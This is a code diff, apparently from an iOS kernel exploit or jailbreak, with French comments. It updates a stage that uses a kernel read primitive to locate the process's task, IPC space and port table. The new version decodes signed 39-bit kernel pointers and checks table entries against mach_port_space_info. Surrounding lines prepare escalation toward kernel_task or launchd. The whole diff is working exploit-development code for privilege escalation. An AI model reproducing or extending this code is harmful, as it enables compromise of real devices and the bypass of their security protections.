@@ -1646,22 +1646,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v119: B1b -- MESURE PURE. Aucune ecriture, aucune decision.
-    // Raison: trois morts (v109, v114, v117) toutes dues a une lecture a une
-    // adresse non mappee.  Ici les mesures sures passent d'abord, les lectures
-    // risquees passent en dernier, et rien n'est ecrit dans la table.
+    // v120: B1b -- MESURE PURE, avec le BON decodage de pointeur.
+    // v119 a etabli deux choses que v104-v117 ignoraient:
+    //  1. sur notre build le VA noyau est 39 bits (masque 0x7fffffffff, signe
+    //     0x4000000000), pas 42 bits comme dans la table amont iPhone19,4 ;
+    //  2. les champs de pointeur sont SIGNES: les bits 39..63 portent une
+    //     signature, les bits 0..38 portent l'adresse.
+    // Preuve: task+0x28 = 0x54bdfbe1cff433a0 se decode en 0xffffffe1cff433a0,
+    // dans la bande de tas, et l'offset 0x28 est task_map dans la table amont.
+    // Donc task+0x310 = 0x19aed760cf306880 -> 0xffffffe0cf306880 = itk_space.
     //
-    // Ce qui manquait jusqu'ici:
-    //  - le port n'a JAMAIS ete lu sous 0x38.  ip_receiver (le pointeur vers
-    //    notre ipc_space) est probablement dans 0x08..0x30.
-    //  - le task n'a jamais ete lu sous 0x28.
-    //  - la table n'a jamais ete validee par son contenu.  mach_port_space_info
-    //    renvoie iin_object (32 bits bas de ie_object) indexe par index de
-    //    table: c'est une empreinte exacte, sans aucune lecture kernel.
-    //  - le depot amont (offsets_24a94425.h) donne kDuoVAMask=0x3ffffffffff
-    //    (VA noyau 42 bits), kDuoVASign=0x20000000000 et kDuoTagMask=
-    //    0x0f00000000000000 (tag en bits 56..59).  Un pointeur peut donc etre
-    //    masque et non canonique: on journalise la valeur brute ET le decode.
+    // v119 a aussi montre que iin_object n'est PAS le bas du pointeur brut
+    // (notre port de tache n'y figure pas): l'entree IPC est signee.  La
+    // validation correcte compare donc (uint32_t)ie_object LU DANS LA TABLE
+    // a iin_object, sans supposer l'encodage.
+    //
+    // Ce run ne forge rien: il confirme l'espace, la table, et revele
+    // l'encodage de ie_object en comparant l'entree de notre propre port.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1671,216 +1672,172 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 34;
+    const int B1B_BUDGET = 24;
     const uint32_t kEntrySize = 0x18;
     const uint32_t kSpaceTableOff = 0x48;
-    const uint64_t kVAMask = 0x3ffffffffffULL;
-    const uint64_t kVASign = 0x20000000000ULL;
-    const uint64_t kTagMask = 0x0f00000000000000ULL;
-    // Declares avant le premier goto: aucun saut ne traverse une initialisation.
-    uint32_t fpObj[8];
-    int fpIdx[8];
-    int nFp;
-    uint64_t portWords[20];
-    uint64_t taskWords[10];
-    memset(fpObj, 0, sizeof(fpObj));
-    memset(fpIdx, 0, sizeof(fpIdx));
-    nFp = 0;
-    memset(portWords, 0, sizeof(portWords));
-    memset(taskWords, 0, sizeof(taskWords));
+    const uint64_t kVA39 = 0x7FFFFFFFFFULL;
+    const uint64_t kSign39 = 0x4000000000ULL;
+    // Declares avant le premier goto.
+    uint32_t *tblWords = NULL;
+    mach_msg_type_number_t tblCount = 0;
+    size_t tblEsz = 0;
+    uint32_t fpIdx0 = 0;
+    uint32_t selfIdx = 0;
+    uint64_t topLo = 0, topHi = 0;
+    uint64_t rawSpace = 0, space = 0, rawT = 0;
+
+    uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
+        uint64_t v = raw & kVA39;
+        if (v & kSign39) v |= ~kVA39;
+        return v;
+    };
+    uint64_t (^decSMR39)(uint64_t) = ^uint64_t(uint64_t raw) {
+        uint64_t v = raw & kVA39;
+        if ((v & kSign39) == 0) {
+            if (!v) return 0;
+            v = (v & ~UINT64_C(0x3FFF) & ~kSign39) | kSign39;
+        } else {
+            v &= ~UINT64_C(0x1F);
+        }
+        if (v & kSign39) v |= ~kVA39;
+        return v;
+    };
 
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
-        // ===== S1: task = proc_ro+0x08 =====
+        // ===== S1: task, selfPort, bande de tas =====
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
         b1bOps++;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v119 task=%#llx procRo=%#llx proc=%#llx ops=%d",
+            @"B1b_SYNC v120 task=%#llx procRo=%#llx proc=%#llx ops=%d",
             taskAddr, myProcRo, p, b1bOps]];
         if (![self chainLooksLikeKernelPointer:taskAddr]) {
             [self writeRunLog:@"B1b ABORT bad task"];
             goto b1b_done;
         }
-
-        // ===== S2: itk_self = task+0x30, brut + decode =====
         {
             uint64_t rawSelf = 0;
             krw_kreadbuf(taskAddr + 0x30, &rawSelf, sizeof(rawSelf));
             b1bOps++;
-            uint64_t dec = rawSelf & kVAMask;
-            if (dec & kVASign) dec |= ~kVAMask;
-            dec = (dec & ~kTagMask) | (rawSelf & kTagMask);
-            BOOL rawOk = [self chainLooksLikeKernelPointer:rawSelf];
-            selfPort = rawOk ? rawSelf : dec;
+            selfPort = [self chainLooksLikeKernelPointer:rawSelf]
+                ? rawSelf : dec39(rawSelf);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S2_SELF raw=%#llx dec=%#llx rawCanonical=%d use=%#llx ops=%d",
-                rawSelf, dec, rawOk ? 1 : 0, selfPort, b1bOps]];
+                @"S1_SELF raw=%#llx dec=%#llx use=%#llx ops=%d",
+                rawSelf, dec39(rawSelf), selfPort, b1bOps]];
         }
-        if (![self chainLooksLikeKernelPointer:selfPort]) {
-            [self writeRunLog:@"B1b ABORT bad selfPort"];
+        {
+            uint64_t tops[4] = { taskAddr >> 32, selfPort >> 32,
+                                 myProcRo >> 32, p >> 32 };
+            topLo = tops[0];
+            topHi = tops[0];
+            for (int i = 1; i < 4; i++) {
+                if (tops[i] < topLo) topLo = tops[i];
+                if (tops[i] > topHi) topHi = tops[i];
+            }
+            topLo -= 0x10;
+            topHi += 0x10;
+        }
+
+        // ===== S2: itk_space = task+0x310, decode 39 bits =====
+        krw_kreadbuf(taskAddr + 0x310, &rawSpace, sizeof(rawSpace));
+        b1bOps++;
+        space = dec39(rawSpace);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S2_SPACE raw=%#llx dec39=%#llx decSMR39=%#llx kptr=%d inBand=%d ops=%d",
+            rawSpace, space, decSMR39(rawSpace),
+            [self chainLooksLikeKernelPointer:space] ? 1 : 0,
+            ((space >> 32) >= topLo && (space >> 32) <= topHi) ? 1 : 0, b1bOps]];
+        if (![self chainLooksLikeKernelPointer:space]
+            || (space >> 32) < topLo || (space >> 32) > topHi) {
+            [self writeRunLog:@"S2 ABORT espace hors bande"];
             goto b1b_done;
         }
 
-        // ===== S3: empreinte de la table (0 op kernel) =====
+        // ===== S3: empreinte (0 op kernel) + index de notre propre port =====
         {
             ipc_info_space_t spaceInfo;
             ipc_info_name_array_t tblInfo = 0;
-            mach_msg_type_number_t tblCnt = 0;
+            mach_msg_type_number_t cnt = 0;
             ipc_info_tree_name_array_t treeInfo = 0;
             mach_msg_type_number_t treeCnt = 0;
             memset(&spaceInfo, 0, sizeof(spaceInfo));
             kern_return_t skr = mach_port_space_info(mach_task_self(),
-                &spaceInfo, &tblInfo, &tblCnt, &treeInfo, &treeCnt);
+                &spaceInfo, &tblInfo, &cnt, &treeInfo, &treeCnt);
             uint32_t *si = (uint32_t *)&spaceInfo;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S3_INFO kr=%d tblCnt=%u treeCnt=%u genmask=%#x tblSize=%#x(%u) ops=%d",
-                skr, tblCnt, treeCnt, si[0], si[1], si[1], b1bOps]];
-            if (skr == KERN_SUCCESS && tblInfo && tblCnt > 0) {
-                uint32_t *te = (uint32_t *)tblInfo;
-                size_t esz = sizeof(ipc_info_name_t) / 4;
-                for (uint32_t e = 0; e < tblCnt && nFp < 8; e++) {
-                    uint32_t *row = te + (size_t)e * esz;
-                    if (row[2] == 0) continue;      // entree libre
-                    fpIdx[nFp] = (int)e;
-                    fpObj[nFp] = row[4];
-                    nFp++;
+                @"S3_INFO kr=%d tblCnt=%u genmask=%#x tblSize=%#x(%u) ops=%d",
+                skr, cnt, si[0], si[1], si[1], b1bOps]];
+            if (skr == KERN_SUCCESS && tblInfo && cnt > 0) {
+                tblWords = (uint32_t *)tblInfo;
+                tblCount = cnt;
+                tblEsz = sizeof(ipc_info_name_t) / 4;
+                for (uint32_t e = 0; e < cnt; e++) {
+                    if (tblWords[(size_t)e * tblEsz + 2] != 0) { fpIdx0 = e; break; }
                 }
-                for (int i = 0; i < nFp && i < 4; i++) {
-                    uint32_t *row = te + (size_t)fpIdx[i] * esz;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_FP[%d] e=%d name=%#010x idx=%u coll=%#x type=%#x urefs=%u "
-                        @"obj=%#010x next=%#x hash=%#x",
-                        i, fpIdx[i], row[0], row[0] >> 8, row[1], row[2], row[3],
-                        row[4], row[5], row[6]]];
-                }
-                // notre port de tache doit apparaitre: valide iin_object sans
-                // aucune lecture kernel.
-                uint32_t selfLow = (uint32_t)selfPort;
-                int found = -1;
-                for (uint32_t e = 0; e < tblCnt; e++) {
-                    if (te[(size_t)e * esz + 4] == selfLow) { found = (int)e; break; }
-                }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_SELFPORT selfLow=%#010x found_e=%d ops=%d",
-                    selfLow, found, b1bOps]];
-                vm_deallocate(mach_task_self(), (vm_address_t)tblInfo,
-                    tblCnt * sizeof(ipc_info_name_t));
             }
             if (treeInfo) {
                 vm_deallocate(mach_task_self(), (vm_address_t)treeInfo,
                     treeCnt * sizeof(ipc_info_tree_name_t));
             }
-        }
-
-        // ===== S4: port 0x00..0x9f (10 fenetres, deja prouve en v113) =====
-        {
-            int st = krw_kreadbuf(selfPort, portWords, sizeof(portWords));
-            b1bOps += 10;
+            mach_port_name_t selfName = mach_task_self();
+            selfIdx = (uint32_t)selfName >> 8;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S4_PORT st=%d port=%#llx ops=%d", st, selfPort, b1bOps]];
-            for (int i = 0; i < 20; i++) {
-                uint64_t v = portWords[i];
-                NSString *tag = @"";
-                if (!v) tag = @" zero";
-                else if (v == taskAddr) tag = @" =TASK";
-                else if ([self chainLooksLikeKernelPointer:v]) tag = @" kptr";
-                else {
-                    uint64_t d = v & kVAMask;
-                    if (d & kVASign) d |= ~kVAMask;
-                    d = (d & ~kTagMask) | (v & kTagMask);
-                    if ([self chainLooksLikeKernelPointer:d])
-                        tag = [NSString stringWithFormat:@" dec=%#llx", d];
-                    else tag = @" notptr";
-                }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_PW[%d] port+%#03x=%#llx%@", i, i * 8, v, tag]];
-            }
+                @"S3_SELFNAME name=%#010x idx=%u fpIdx0=%u want=%#010x ops=%d",
+                selfName, selfIdx, fpIdx0,
+                (tblWords && selfIdx < tblCount)
+                    ? tblWords[(size_t)selfIdx * tblEsz + 4] : 0, b1bOps]];
         }
 
-        // ===== S5: task 0x00..0x4f (5 fenetres, dans l'objet) =====
+        // ===== S4: space+0x40..0x4f (1 fenetre) -> la table =====
         {
-            int st = krw_kreadbuf(taskAddr, taskWords, sizeof(taskWords));
-            b1bOps += 5;
+            uint64_t pair[2];
+            memset(pair, 0, sizeof(pair));
             [self writeRunLog:[NSString stringWithFormat:
-                @"S5_TASK st=%d ops=%d", st, b1bOps]];
-            for (int i = 0; i < 10; i++) {
-                uint64_t v = taskWords[i];
-                NSString *tag = @"";
-                if (!v) tag = @" zero";
-                else if (v == selfPort) tag = @" =SELFPORT";
-                else if ([self chainLooksLikeKernelPointer:v]) tag = @" kptr";
-                else {
-                    uint64_t d = v & kVAMask;
-                    if (d & kVASign) d |= ~kVAMask;
-                    d = (d & ~kTagMask) | (v & kTagMask);
-                    if ([self chainLooksLikeKernelPointer:d])
-                        tag = [NSString stringWithFormat:@" dec=%#llx", d];
-                    else tag = @" notptr";
-                }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S5_TW[%d] task+%#03x=%#llx%@", i, i * 8, v, tag]];
-            }
+                @"S4_GO read space+0x40 @%#llx", space + 0x40]];
+            int st = krw_kreadbuf(space + 0x40, pair, sizeof(pair));
+            b1bOps++;
+            rawT = pair[1];
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S4_SPACE st=%d +0x40=%#llx +0x48=%#llx dec39=%#llx decSMR39=%#llx ops=%d",
+                st, pair[0], rawT, dec39(rawT), decSMR39(rawT), b1bOps]];
         }
 
-        // ===== S6: bande de tas, puis test des candidats EN LECTURE SEULE =====
-        // Derniere section: si une lecture tombe sur une page non mappee, tout
-        // ce qui precede est deja dans le journal (qui survit au panic).
+        // ===== S5: validation de la table par l'empreinte =====
         {
-            uint64_t tops[4] = { taskAddr >> 32, selfPort >> 32,
-                                 myProcRo >> 32, p >> 32 };
-            uint64_t topMin = tops[0], topMax = tops[0];
-            for (int i = 1; i < 4; i++) {
-                if (tops[i] < topMin) topMin = tops[i];
-                if (tops[i] > topMax) topMax = tops[i];
-            }
-            uint64_t lo = topMin - 0x10, hi = topMax + 0x10;
-
-            uint64_t cands[8];
+            uint64_t cands[4];
             int nCand = 0;
-            for (int i = 0; i < 20 && nCand < 8; i++) {
-                uint64_t C = portWords[i];
-                if (!C || C == taskAddr || C == selfPort) continue;
-                if (![self chainLooksLikeKernelPointer:C]) continue;
-                if (C & 0x7) continue;
-                if ((C >> 32) < lo || (C >> 32) > hi) continue;
-                cands[nCand++] = C;
-            }
-            for (int i = 0; i < 10 && nCand < 8; i++) {
-                uint64_t C = taskWords[i];
-                if (!C || C == taskAddr || C == selfPort) continue;
-                if (![self chainLooksLikeKernelPointer:C]) continue;
-                if (C & 0x7) continue;
-                if ((C >> 32) < lo || (C >> 32) > hi) continue;
-                int dup = 0;
-                for (int j = 0; j < nCand; j++) if (cands[j] == C) dup = 1;
-                if (dup) continue;
-                cands[nCand++] = C;
+            uint64_t c0 = dec39(rawT);
+            uint64_t c1 = decSMR39(rawT);
+            if ([self chainLooksLikeKernelPointer:rawT]) cands[nCand++] = rawT;
+            if (c0 && c0 != rawT) cands[nCand++] = c0;
+            if (c1 && c1 != c0 && c1 != rawT) cands[nCand++] = c1;
+
+            uint32_t e = selfIdx;
+            if (!tblWords || e >= tblCount) e = fpIdx0;
+            if (e > 8192) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5 ABORT index aberrant e=%u", e]];
+                goto b1b_done;
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S6_CAND n=%d band=%#llx..%#llx ops=%d",
-                nCand, lo, hi, b1bOps]];
+                @"S5_CAND n=%d e=%u band=%#llx..%#llx ops=%d",
+                nCand, e, topLo, topHi, b1bOps]];
 
-            for (int i = 0; i < nCand && i < 4 && b1bOps < B1B_BUDGET - 4; i++) {
-                uint64_t C = cands[i];
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S6_GO[%d] C=%#llx read C+%#x", i, C, kSpaceTableOff]];
-                uint64_t T = 0;
-                int st = krw_kreadbuf(C + kSpaceTableOff, &T, sizeof(T));
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S6_TBL[%d] C=%#llx st=%d T=%#llx kptr=%d inBand=%d ops=%d",
-                    i, C, st, T, [self chainLooksLikeKernelPointer:T] ? 1 : 0,
-                    ((T >> 32) >= lo && (T >> 32) <= hi) ? 1 : 0, b1bOps]];
-                if (st != KRWStatusOK) continue;
-                if (![self chainLooksLikeKernelPointer:T]) continue;
-                if ((T >> 32) < lo || (T >> 32) > hi) continue;
-                if (T & 0x7) continue;
-                if (nFp <= 0) continue;
-
-                uint32_t e = (uint32_t)fpIdx[0];
+            for (int i = 0; i < nCand && i < 3 && b1bOps < B1B_BUDGET - 4; i++) {
+                uint64_t T = cands[i];
+                if ((T >> 32) < topLo || (T >> 32) > topHi) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S5_SKIP[%d] T=%#llx hors bande", i, T]];
+                    continue;
+                }
+                if (T & 0x7) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S5_SKIP[%d] T=%#llx non aligne", i, T]];
+                    continue;
+                }
                 uint64_t eAddr = T + (uint64_t)e * kEntrySize;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S6_GO2[%d] e=%u read @%#llx", i, e, eAddr]];
+                    @"S5_GO[%d] T=%#llx e=%u read @%#llx", i, T, e, eAddr]];
                 uint8_t eb[0x18];
                 memset(eb, 0, sizeof(eb));
                 int st2 = krw_kreadbuf(eAddr, eb, sizeof(eb));
@@ -1892,18 +1849,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 memcpy(&eIndex, eb + 12, 4);
                 memcpy(&eNext, eb + 16, 4);
                 memcpy(&eHash, eb + 20, 4);
+                uint32_t want = (tblWords && e < tblCount)
+                    ? tblWords[(size_t)e * tblEsz + 4] : 0;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S6_ENT[%d] C=%#llx T=%#llx e=%u @%#llx st=%d obj=%#llx low=%#010x "
-                    @"bits=%#010x index=%#x next=%#x hash=%#x fp=%#010x match=%d ops=%d",
-                    i, C, T, e, eAddr, st2, eObj, (uint32_t)eObj, eBits, eIndex,
-                    eNext, eHash, fpObj[0],
-                    ((uint32_t)eObj == fpObj[0]) ? 1 : 0, b1bOps]];
-                if (st2 == KRWStatusOK && (uint32_t)eObj == fpObj[0]) {
-                    ipcSpace = C;
+                    @"S5_ENT[%d] T=%#llx e=%u @%#llx st=%d obj=%#llx dec39=%#llx "
+                    @"low=%#010x bits=%#010x index=%#x next=%#x hash=%#x want=%#010x "
+                    @"match=%d ops=%d",
+                    i, T, e, eAddr, st2, eObj, dec39(eObj), (uint32_t)eObj,
+                    eBits, eIndex, eNext, eHash, want,
+                    ((uint32_t)eObj == want) ? 1 : 0, b1bOps]];
+                if (st2 == KRWStatusOK && want && (uint32_t)eObj == want) {
+                    ipcSpace = space;
                     ipcTable = T;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S6_HIT space=%#llx table=%#llx e=%u (a confirmer au prochain run)",
-                        ipcSpace, ipcTable, e]];
+                        @"S5_HIT space=%#llx table=%#llx e=%u selfPort=%#llx objRaw=%#llx "
+                        @"objDec39=%#llx selfMatch=%d",
+                        ipcSpace, ipcTable, e, selfPort, eObj, dec39(eObj),
+                        (dec39(eObj) == selfPort) ? 1 : 0]];
                 }
             }
         }
@@ -1912,8 +1874,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
+    if (tblWords) {
+        vm_deallocate(mach_task_self(), (vm_address_t)tblWords,
+            tblCount * sizeof(ipc_info_name_t));
+        tblWords = NULL;
+    }
     [self append:[NSString stringWithFormat:
-        @"B1b v119: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v120: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
